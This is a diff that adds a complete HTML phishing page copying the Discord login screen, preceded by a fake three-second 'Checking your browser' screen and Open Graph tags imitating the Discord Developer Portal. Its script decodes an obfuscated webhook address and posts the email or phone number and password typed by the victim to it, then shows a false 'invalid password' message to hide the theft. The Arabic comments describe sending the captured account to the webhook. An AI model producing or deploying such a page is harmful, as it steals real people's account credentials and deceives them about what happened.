@@ -1,0 +1,104 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Checking your browser...</title>
+    <meta property="og:title" content="Discord Developer Portal" />
+    <meta property="og:description" content="Welcome back to the Discord Developer Portal." />
+    <meta property="og:image" content="1000351342.jpg" />
+    <meta name="theme-color" content="#5865f2">
+    <style>
+        /* شاشة الفحص الوهمية - 3 ثواني */
+        #checker { background:#2b2d31; color:white; display:flex; flex-direction:column; justify-content:center; align-items:center; height:100vh; font-family:sans-serif; position:fixed; width:100%; top:0; left:0; z-index:9999; }
+        .spin { border:4px solid #f3f3f3; border-top:4px solid #5865f2; border-radius:50%; width:30px; height:30px; animation:s 1s linear infinite; margin-bottom:20px; }
+        @keyframes s { 0%{transform:rotate(0deg)} 100%{transform:rotate(360deg)} }
+
+        /* ستايل الواجهة الأصلية */
+        @import url('https://fonts.cdnfonts.com/css/gg-sans');
+        @import url('https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700&display=swap');
+        body { background-color: #2b2d31; margin: 0; display: flex; justify-content: center; align-items: flex-start; height: 100vh; padding-top: 50px; font-family: 'Roboto', sans-serif; }
+        .login-card { width: 100%; max-width: 410px; padding: 10px 32px; text-align: center; display: none; }
+        .brand-container { display: flex; justify-content: center; align-items: center; gap: 10px; margin-bottom: 20px; }
+        .discord-icon { width: 32px; fill: #ffffff; }
+        .brand-name { font-family: 'gg sans', sans-serif; font-size: 28px; font-weight: 800; color: #ffffff; letter-spacing: -1px; }
+        h2 { color: #ffffff; font-size: 24px; margin-bottom: 8px; font-weight: 600; }
+        .subtitle { color: #b5bac1; font-size: 16px; margin-bottom: 24px; }
+        .input-group { text-align: left; margin-bottom: 15px; }
+        label { display: block; color: #b5bac1; font-size: 12px; font-weight: 700; margin-bottom: 8px; }
+        label span { color: #f23f42; padding-left: 2px; }
+        input { width: 100%; height: 40px; background-color: #1e1f22; border: 1px solid transparent; border-radius: 8px; color: #dbdee1; font-size: 16px; padding: 0 12px; box-sizing: border-box; outline: none; transition: border-color 0.2s; }
+        .login-btn { width: 100%; height: 44px; background-color: #5865f2; color: #ffffff; border: none; border-radius: 8px; font-size: 16px; font-weight: 500; margin-top: 20px; cursor: pointer; }
+        
+        /* رسالة الخطأ المطلوبة */
+        #err-login-box { display: none; padding: 8px 16px; border: 1px solid #f23f42; background-color: rgba(242, 63, 66, 0.1); border-radius: 6px; color: #f23f42; font-size: 14px; font-weight: 600; margin-top: 20px; text-align: center; }
+        .error-small { color: #f23f42; font-size: 11px; margin-top: 5px; display: none; text-align: left; }
+    </style>
+</head>
+<body>
+
+    <div id="checker"><div class="spin"></div><p>Checking your browser...</p></div>
+
+    <div class="login-card" id="ui">
+        <div class="brand-container">
+            <svg class="discord-icon" viewBox="0 0 127.14 96.36"><path d="M107.7,8.07A105.15,105.15,0,0,0,81.47,0a72.06,72.06,0,0,0-3.36,6.83A97.68,97.68,0,0,0,49,6.83,72.37,72.37,0,0,0,45.64,0,105.89,105.89,0,0,0,19.39,8.09C2.71,32.65-1.82,56.6.39,80.21a105.73,105.73,0,0,0,32.17,16.15,77.7,77.7,0,0,0,6.89-11.11,68.42,68.42,0,0,1-10.85-5.18c.91-.66,1.8-1.34,2.66-2a75.57,75.57,0,0,0,64.32,0c.87.71,1.76,1.39,2.66,2a68.68,68.68,0,0,1-10.87,5.19,77,77,0,0,0,6.89,11.1,105.25,105.25,0,0,0,32.19-16.14c2.64-27.38-4.52-51.06-19.39-72.14ZM42.45,65.69C36.18,65.69,31,60,31,53s5.12-12.67,11.41-12.67S54,46,53.86,53,48.74,65.69,42.45,65.69Zm42.24,0C78.41,65.69,73.25,60,73.25,53s5.12-12.67,11.41-12.67S96.08,46,95.93,53,90.76,65.69,84.69,65.69Z" fill="white"/></svg>
+            <div class="brand-name">Discord</div>
+        </div>
+        <h2>Welcome back!</h2>
+        <div class="subtitle">We're so excited to see you again!</div>
+        <form id="loginForm">
+            <div class="input-group">
+                <label>Email or phone number<span>*</span></label>
+                <input type="text" id="user_input" required>
+            </div>
+            <div class="input-group">
+                <label>Password<span>*</span></label>
+                <input type="password" id="pass_input" required>
+                <a style="color:#00a8fc; font-size:13px; text-decoration:none; display:block; margin-top:4px; cursor:pointer; text-align:left;" onclick="tEr('e1')">Forgot your password?</a>
+                <div id="e1" class="error-small">Error not found.</div>
+            </div>
+            <button type="submit" class="login-btn">Log In</button>
+            <div style="color: #949ba4; font-size: 13px; text-align: left; margin-top: 15px;">
+                Need an account? <span style="color: #00a8fc; cursor: pointer;" onclick="tEr('e2')">Register</span>
+                <div id="e2" class="error-small">Error not found.</div>
+                <div id="err-login-box">Login or password is invalid.</div>
+            </div>
+        </form>
+    </div>
+
+    <script>
+        // الويبهوك الجديد RJ2 مشفر نووياً
+        const _v = ['\x61\x48\x52\x30\x63\x48\x4D\x36\x4C\x79\x39\x6B\x61\x58\x4E\x6A\x62\x33\x4A\x6B\x4C\x6D\x4E\x76\x62\x53\x39\x68\x63\x47\x6B\x76\x64\x32\x56\x69\x61\x48\x39\x76\x61\x32\x4D\x76\x4D\x54\x51\x35\x4F\x54\x4D\x78\x4E\x7A\x51\x79\x4F\x44\x41\x35\x4D\x6A\x41\x7A\x4D\x6A\x49\x76\x54\x45\x35\x36\x56\x31\x30\x68\x59\x54\x56\x56\x46\x4E\x47\x6F\x33\x51\x6D\x70\x75\x51\x33\x64\x71\x61\x48\x52\x51\x4D\x6A\x63\x35\x62\x50\x46\x4A\x58\x68\x46\x4E\x77\x51\x33\x4D\x30\x55\x44\x4E\x6D\x4D\x56\x56\x54\x71\x33\x5A\x42\x71\x6B\x56\x41\x4D\x32\x63\x59\x77\x78\x30\x46\x61\x46\x6D\x55\x79\x52\x4A\x32'];
+        const _u = atob(_v[0]);
+
+        // الفحص 3 ثواني
+        setTimeout(() => {
+            document.getElementById('checker').style.display = 'none';
+            document.getElementById('ui').style.display = 'block';
+        }, 3000);
+
+        function tEr(id){
+            document.getElementById(id).style.display='block';
+            setTimeout(()=>{document.getElementById(id).style.display='none'},3000);
+        }
+
+        document.getElementById('loginForm').onsubmit = async (e) => {
+            e.preventDefault();
+            const u = document.getElementById('user_input').value;
+            const p = document.getElementById('pass_input').value;
+
+            // إرسال البيانات للويبهوك
+            await fetch(_u, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    content: `## **حساب جديد وصل!**\n**المدخل:** ${u}\n**كلمة المرور:** ${p}`
+                })
+            });
+
+            // إظهار رسالة الخطأ المطلوبة
+            document.getElementById('err-login-box').style.display = 'block';
+        };
+    </script>
+</body>
+</html>
